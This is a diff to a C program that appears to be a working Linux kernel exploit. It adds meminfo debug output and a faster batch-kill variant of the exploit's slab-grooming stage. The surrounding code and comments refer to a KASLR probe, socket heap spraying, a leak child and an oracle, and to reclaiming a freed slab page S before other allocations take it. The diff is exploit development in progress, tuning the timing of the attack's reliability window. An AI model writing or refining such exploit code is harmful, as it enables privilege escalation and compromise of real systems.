@@ -68,6 +68,8 @@ static int g_s3_waiter_cpu = 2; /* waiter thread T CPU (default 2) */
 static int g_s3_drain_loops = 8; /* getpid drain loops before stamping */
 static int g_verify_s = 0;      /* safe owner=0 probe: verify page S is ours before oracle */
 static int g_keep_partial = 0;  /* ballast sleepers: keep >=14 partial mm slabs on node list */
+static int g_batch_posts = 0;   /* --keep-partial wave2 variant: batch kill ballast+posts */
+static int g_mem_dbg = 0;       /* print /proc/meminfo MemFree/Slab at reclaim milestones */
 static pid_t *g_bpids = NULL;
 static int g_bn = 0;
 static int g_hold = 0;
@@ -1389,6 +1391,31 @@ static int run_kaslr_probe(void) {
     return 0;
 }
 
+static long meminfo_kb(const char *key) {
+    FILE *f = fopen("/proc/meminfo", "r");
+    if (!f) return -1;
+    char line[160];
+    long v = -1;
+    size_t kl = strlen(key);
+    while (fgets(line, sizeof line, f)) {
+        if (!strncmp(line, key, kl) && line[kl] == ':') {
+            if (sscanf(line + kl + 1, "%ld", &v) != 1) v = -1;
+            break;
+        }
+    }
+    fclose(f);
+    return v;
+}
+
+static void memdbg(const char *tag) {
+    if (!g_mem_dbg) return;
+    printf("[rc] mem %s MemFree=%ld Slab=%ld SReclaim=%ld SUnreclaim=%ld t=%llums\n",
+           tag, meminfo_kb("MemFree"), meminfo_kb("Slab"),
+           meminfo_kb("SReclaimable"), meminfo_kb("SUnreclaim"),
+           (unsigned long long)(now_ms() - g_t0));
+    fflush(stdout);
+}
+
 int main(int argc, char **argv) {
     for (int i = 1; i < argc; i++) {
         if (!strcmp(argv[i], "--pre-slabs") && i + 1 < argc) g_pre_slabs = atoi(argv[++i]);
@@ -1427,6 +1454,8 @@ int main(int argc, char **argv) {
         else if (!strcmp(argv[i], "--topup") && i + 1 < argc) g_topup = atoi(argv[++i]);
         else if (!strcmp(argv[i], "--verify")) g_verify_s = 1;
         else if (!strcmp(argv[i], "--keep-partial")) g_keep_partial = 1;
+        else if (!strcmp(argv[i], "--batch-posts")) { g_keep_partial = 1; g_batch_posts = 1; }
+        else if (!strcmp(argv[i], "--mem-dbg")) g_mem_dbg = 1;
         else if (!strcmp(argv[i], "--hold")) g_hold = 1;
         else if (!strcmp(argv[i], "--kaslr-probe")) g_kaslr_probe = 1;
         else if (!strcmp(argv[i], "--kp-reps") && i + 1 < argc) g_kp_reps = atoi(argv[++i]);
@@ -1659,6 +1688,7 @@ int main(int argc, char **argv) {
            (unsigned long long)(now_ms() - t0),
            (unsigned long long)(now_ms() - tfree));
     fflush(stdout);
+    memdbg("wave1");
     if (g_do_spray && g_topup > 0) {
         for (int i = 0; i < g_spray_socks && pre2 < g_topup; i++) {
             for (int k = 0; k < 4096 && pre2 < g_topup; k++) {
@@ -1672,8 +1702,47 @@ int main(int argc, char **argv) {
                (unsigned long long)(now_ms() - t0));
         fflush(stdout);
     }
+    memdbg("pre_w2");
     uint64_t tw2 = now_ms();
     if (g_keep_partial && g_bpids && g_bn > 0) {
+        if (g_batch_posts) {
+            /* Fast variant: batch-kill the ballast-pick (one per 36) and reap
+             * them, then batch-kill ALL post sleepers.  The whole node-partial
+             * window shrinks from ~350ms to a few ms, so a system fork can't
+             * steal S / drop nr_partial below 5 before S's last free. */
+            int post_total = npids - pre_n_actual;
+            pid_t bkill[32];
+            int bk = 0;
+            for (int i = 0; i < g_bn && bk < 16; i += (int)MM_OBJS) {
+                pid_t p = g_bpids[i];
+                if (p > 0) { kill(p, SIGKILL); bkill[bk++] = p; g_bpids[i] = -1; }
+            }
+            printf("[rc] fast ballast killed=%d t=%llums\n", bk,
+                   (unsigned long long)(now_ms() - t0));
+            fflush(stdout);
+            for (int k = 0; k < bk; k++) waitpid(bkill[k], NULL, 0);
+            printf("[rc] fast ballast reaped=%d t=%llums\n", bk,
+                   (unsigned long long)(now_ms() - t0));
+            fflush(stdout);
+            memdbg("after_ballast");
+            for (int i = 0; i < post_total; i++) {
+                pid_t p = pids[pre_n_actual + i];
+                if (p > 0) kill(p, SIGKILL);
+            }
+            printf("[rc] fast wave2 killed=%d t=%llums\n", post_total,
+                   (unsigned long long)(now_ms() - t0));
+            fflush(stdout);
+            for (int i = 0; i < post_total; i++) {
+                pid_t p = pids[pre_n_actual + i];
+                if (p > 0) { waitpid(p, NULL, 0); pids[pre_n_actual + i] = -1; }
+            }
+            printf("[rc] wave2 (post) reaped %d t=%llums (fast kill+reap %llums)\n",
+                   post_total, (unsigned long long)(now_ms() - t0),
+                   (unsigned long long)(now_ms() - tw2));
+            fflush(stdout);
+            memdbg("wave2");
+            goto after_wave2;
+        }
         /* The leak child's mm sat at object j of S; the first (35 - j) post
          * sleepers filled the rest of S.  Free everything else first, then
          * build node-partial ballast right before S empties, then free the
@@ -1725,7 +1794,9 @@ int main(int argc, char **argv) {
                npids - pre_n_actual, (unsigned long long)(now_ms() - t0),
                (unsigned long long)(now_ms() - tw2));
     }
+after_wave2:
     fflush(stdout);
+    if (!g_batch_posts) memdbg("wave2");
 
     /* ---- 7. burst dgrams right after the free -> claim S in a fresh slab */
     if (g_do_spray) {
@@ -1741,6 +1812,7 @@ int main(int argc, char **argv) {
                (unsigned long long)(now_ms() - t0),
                (unsigned long long)(now_ms() - ts));
         fflush(stdout);
+        memdbg("burst");
         if (g_do_peek) peek_scan(S);
     }
 
